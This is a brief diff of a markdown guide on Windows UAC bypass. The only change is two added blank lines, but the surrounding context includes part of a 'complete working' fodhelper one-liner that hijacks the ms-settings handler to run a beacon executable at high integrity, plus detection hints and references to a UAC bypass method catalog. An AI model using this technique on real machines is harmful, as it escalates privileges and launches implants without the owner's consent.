@@ -44,6 +44,7 @@ since a standard user can create it.
 ## Complete working commands
 
 ### fodhelper (most reliable one-liner)
+
 ```powershell
 # Hijack the ms-settings handler; fodhelper auto-elevates and executes it at High integrity
 $cmd = "cmd.exe /c start C:\Windows\Tasks\beacon.exe"
@@ -145,6 +146,7 @@ flags the whole process tree of a UAC bypass.
   processes parented to `fodhelper`/`eventvwr`.
 
 ## References
+
 - hfiref0x/UACME (method catalog incl. m33 fodhelper, reg-symlink evasion)
 - g3tsyst3m.com — "Creative UAC Bypass Methods for the Modern Era" (2025 updates: ctfmon patched,
   IEditionUpgradeManager COM bypass)
